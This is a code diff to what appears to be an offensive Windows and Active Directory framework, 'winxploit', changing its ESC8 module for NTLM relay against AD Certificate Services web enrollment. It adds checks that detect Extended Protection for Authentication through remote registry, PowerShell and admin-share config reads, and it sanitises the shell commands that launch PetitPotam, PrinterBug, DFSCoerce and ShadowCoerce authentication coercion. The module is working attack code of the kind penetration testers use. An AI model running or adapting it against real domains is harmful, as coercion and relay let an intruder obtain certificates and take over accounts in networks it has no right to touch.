@@ -58,6 +58,7 @@ from winxploit.core.module_result import (
     ModuleResult,
 )
 from winxploit.modules.ad.adcs.certipy_wrapper import CertipyWrapper
+from winxploit.utils.locale import sanitize_command_arg
 
 
 class ESC8Module(BaseModule):
@@ -191,7 +192,12 @@ class ESC8Module(BaseModule):
         )
 
     async def check(self, session: Any) -> CheckResult:
-        """Check if the CA has web enrollment enabled and accessible."""
+        """Check if the CA has web enrollment enabled and accessible.
+
+        Also checks for Extended Protection for Authentication (EPA)
+        which, when enforced, blocks NTLM relay attacks.  EPA detection
+        reduces confidence scoring significantly.
+        """
         wrapper = self._build_wrapper()
 
         try:
@@ -202,10 +208,32 @@ class ESC8Module(BaseModule):
                 stdout_output=True,
             )
 
+            # Check EPA status on the CA host
+            ca_host = self.get_option("CA_HOST")
+            epa_status = await self._check_epa(session)
+
             ca_name = self.get_option("CA_NAME")
             for ca in find_result.cas:
                 if ca.ca_name.lower() == ca_name.lower():
                     if any("ESC8" in v.upper() for v in ca.vulnerabilities):
+                        # EPA enforcement reduces confidence significantly
+                        if epa_status == 2:
+                            return CheckResult(
+                                vulnerable=False,
+                                confidence=0.15,
+                                details=(
+                                    f"CA '{ca_name}' has web enrollment enabled "
+                                    f"but EPA is set to Require (blocks relay)"
+                                ),
+                            )
+                        if epa_status == 1:
+                            return CheckResult.likely_vulnerable(
+                                confidence=0.55,
+                                details=(
+                                    f"CA '{ca_name}' has web enrollment with "
+                                    f"EPA set to Allow (relay may work)"
+                                ),
+                            )
                         return CheckResult.likely_vulnerable(
                             confidence=0.90,
                             details=(
@@ -216,20 +244,45 @@ class ESC8Module(BaseModule):
                     if ca.web_enrollment and ca.web_enrollment.lower() in (
                         "enabled", "true", "yes",
                     ):
+                        # Adjust confidence based on EPA status
+                        if epa_status == 2:
+                            return CheckResult(
+                                vulnerable=False,
+                                confidence=0.10,
+                                details=(
+                                    f"CA '{ca_name}' has web enrollment: "
+                                    f"{ca.web_enrollment} but EPA=Require blocks relay"
+                                ),
+                            )
+                        confidence = 0.50 if epa_status == 1 else 0.75
+                        epa_note = {
+                            0: "EPA not enforced",
+                            1: "EPA=Allow (may still work)",
+                            -1: "EPA status unknown",
+                        }.get(epa_status, "EPA status unknown")
                         return CheckResult.likely_vulnerable(
-                            confidence=0.75,
+                            confidence=confidence,
                             details=(
                                 f"CA '{ca_name}' has web enrollment: "
-                                f"{ca.web_enrollment} (needs EPA check)"
+                                f"{ca.web_enrollment} ({epa_note})"
                             ),
                         )
 
             # Try direct HTTP probe
-            ca_host = self.get_option("CA_HOST")
             probe_ok = await self._probe_web_enrollment(session, ca_host)
             if probe_ok:
+                if epa_status == 2:
+                    return CheckResult(
+                        vulnerable=False,
+                        confidence=0.10,
+                        details=(
+                            f"Web enrollment accessible at {ca_host} "
+                            f"but EPA=Require blocks NTLM relay"
+                        ),
+                    )
+                confidence = 0.55 if epa_status == 1 else 0.80
                 return CheckResult.likely_vulnerable(
-                    confidence=0.80,
+                    confidence=confidence,
                     details=f"Web enrollment endpoint accessible at {ca_host}",
                 )
 
@@ -418,14 +471,115 @@ class ESC8Module(BaseModule):
     # Helpers
     # ======================================================================
 
+    async def _check_epa(self, session: Any) -> int:
+        """Detect Extended Protection for Authentication (EPA) on the CA.
+
+        EPA (Channel Binding Tokens) blocks NTLM relay attacks when set
+        to ``Require``.  This method checks the CA's IIS configuration
+        for the ``extendedProtection`` setting via two approaches:
+
+        1. Registry query: ``HKLM\\SYSTEM\\CurrentControlSet\\Services\\
+           W3SVC\\Parameters\\ExtendedProtection\\tokenChecking``
+        2. IIS ``applicationHost.config`` for ``<extendedProtection>``
+
+        Returns:
+            An integer EPA level:
+
+            - ``-1`` -- Could not determine EPA status.
+            - ``0``  -- None (vulnerable to relay).
+            - ``1``  -- Allow (relay may work in some configurations).
+            - ``2``  -- Require (blocks NTLM relay).
+        """
+        ca_host = self.get_option("CA_HOST")
+        safe_ca_host = sanitize_command_arg(ca_host)
+
+        # Approach 1: Query the registry for EPA tokenChecking value
+        try:
+            reg_cmd = (
+                f"reg query "
+                f"\"\\\\{safe_ca_host}\\HKLM\\SYSTEM\\CurrentControlSet"
+                f"\\Services\\W3SVC\\Parameters\\ExtendedProtection\" "
+                f"/v tokenChecking 2>&1"
+            )
+            result = await session.execute(reg_cmd)
+            stdout = result.stdout if hasattr(result, "stdout") else str(result)
+
+            # Parse REG_DWORD value from output
+            import re as _re
+            match = _re.search(
+                r"tokenChecking\s+REG_DWORD\s+0x([0-9a-fA-F]+)", stdout
+            )
+            if match:
+                return int(match.group(1), 16)
+        except Exception:
+            pass
+
+        # Approach 2: Check IIS config via PowerShell
+        try:
+            ps_cmd = (
+                f"powershell -NoProfile -Command \""
+                f"$ep = (Get-WebConfigurationProperty "
+                f"-Filter 'system.webServer/security/authentication/"
+                f"windowsAuthentication/extendedProtection' "
+                f"-Name tokenChecking -PSPath 'IIS:\\Sites\\Default Web Site"
+                f"\\CertSrv').Value; Write-Output $ep\""
+            )
+            result = await session.execute(ps_cmd)
+            stdout = result.stdout if hasattr(result, "stdout") else str(result)
+            value = stdout.strip().lower()
+
+            epa_map = {
+                "none": 0, "0": 0,
+                "allow": 1, "1": 1,
+                "require": 2, "2": 2,
+            }
+            if value in epa_map:
+                return epa_map[value]
+        except Exception:
+            pass
+
+        # Approach 3: Try remote IIS applicationHost.config read
+        try:
+            config_cmd = (
+                f"type \"\\\\{safe_ca_host}\\c$\\Windows\\System32"
+                f"\\inetsrv\\config\\applicationHost.config\" 2>&1 | "
+                f"findstr /i \"extendedProtection tokenChecking\""
+            )
+            result = await session.execute(config_cmd)
+            stdout = result.stdout if hasattr(result, "stdout") else str(result)
+
+            import re as _re
+            match = _re.search(
+                r"tokenChecking\s*=\s*[\"']?(None|Allow|Require|\d)[\"']?",
+                stdout,
+                _re.IGNORECASE,
+            )
+            if match:
+                val = match.group(1).lower()
+                epa_map = {
+                    "none": 0, "0": 0,
+                    "allow": 1, "1": 1,
+                    "require": 2, "2": 2,
+                }
+                if val in epa_map:
+                    return epa_map[val]
+        except Exception:
+            pass
+
+        return -1  # Could not determine EPA status
+
     async def _probe_web_enrollment(
         self, session: Any, ca_host: str,
     ) -> bool:
         """Probe the CA web enrollment endpoint."""
+        import shlex
+
         try:
+            safe_host = sanitize_command_arg(ca_host)
+            url = f"https://{safe_host}/certsrv/"
             result = await session.execute(
                 f"curl -sk -o /dev/null -w '%{{http_code}}' "
-                f"'https://{ca_host}/certsrv/' --connect-timeout 5"
+                f"{shlex.quote(url)} --connect-timeout 5"
             )
             stdout = result.stdout if hasattr(result, "stdout") else str(result)
             code = stdout.strip().strip("'")
@@ -445,28 +599,43 @@ class ESC8Module(BaseModule):
         ntlm_hash: str | None,
     ) -> bool:
         """Trigger NTLM authentication coercion from the target."""
-        auth = f"{domain}/{username}"
+        import shlex
+
+        # Sanitize all user-provided inputs before shell interpolation
+        safe_target = sanitize_command_arg(target)
+        safe_listener = sanitize_command_arg(listener)
+        safe_domain = sanitize_command_arg(domain)
+        safe_username = sanitize_command_arg(username)
+        safe_password = sanitize_command_arg(password or "")
+
+        auth = f"{safe_domain}/{safe_username}"
         if password:
-            auth += f":{password}"
+            auth += f":{safe_password}"
 
         if method == "PETITPOTAM":
             cmd = (
-                f"python3 -m petitpotam {listener} {target} "
-                f"-u {username} -p '{password or ''}' -d {domain}"
+                f"python3 -m petitpotam {shlex.quote(safe_listener)} {shlex.quote(safe_target)} "
+                f"-u {shlex.quote(safe_username)} -p {shlex.quote(safe_password)} "
+                f"-d {shlex.quote(safe_domain)}"
             )
         elif method == "PRINTERBUG":
             cmd = (
-                f"python3 -m printerbug {auth}@{target} {listener}"
+                f"python3 -m printerbug {shlex.quote(auth + '@' + safe_target)} "
+                f"{shlex.quote(safe_listener)}"
             )
         elif method == "DFSCOERCE":
             cmd = (
-                f"python3 -m dfscoerce -u {username} -p '{password or ''}' "
-                f"-d {domain} {listener} {target}"
+                f"python3 -m dfscoerce -u {shlex.quote(safe_username)} "
+                f"-p {shlex.quote(safe_password)} "
+                f"-d {shlex.quote(safe_domain)} "
+                f"{shlex.quote(safe_listener)} {shlex.quote(safe_target)}"
             )
         elif method == "SHADOWCOERCE":
             cmd = (
-                f"python3 -m shadowcoerce -u {username} -p '{password or ''}' "
-                f"-d {domain} {listener} {target}"
+                f"python3 -m shadowcoerce -u {shlex.quote(safe_username)} "
+                f"-p {shlex.quote(safe_password)} "
+                f"-d {shlex.quote(safe_domain)} "
+                f"{shlex.quote(safe_listener)} {shlex.quote(safe_target)}"
             )
         else:
             return False
@@ -480,10 +649,25 @@ class ESC8Module(BaseModule):
             return False
 
     def _build_wrapper(self) -> CertipyWrapper:
+        """Construct a CertipyWrapper with input validation."""
+        target = self.get_option("RHOST")
+        domain = self.get_option("DOMAIN")
+        username = self.get_option("USERNAME")
+        password = self.get_option("PASSWORD")
+        ntlm_hash = self.get_option("NTLM_HASH")
+
+        sanitize_command_arg(target)
+        sanitize_command_arg(domain)
+        sanitize_command_arg(username)
+        if password:
+            sanitize_command_arg(password)
+        if ntlm_hash:
+            sanitize_command_arg(ntlm_hash)
+
         return CertipyWrapper(
-            target=self.get_option("RHOST"),
-            domain=self.get_option("DOMAIN"),
-            username=self.get_option("USERNAME"),
-            password=self.get_option("PASSWORD"),
-            ntlm_hash=self.get_option("NTLM_HASH"),
+            target=target,
+            domain=domain,
+            username=username,
+            password=password,
+            ntlm_hash=ntlm_hash,
         )
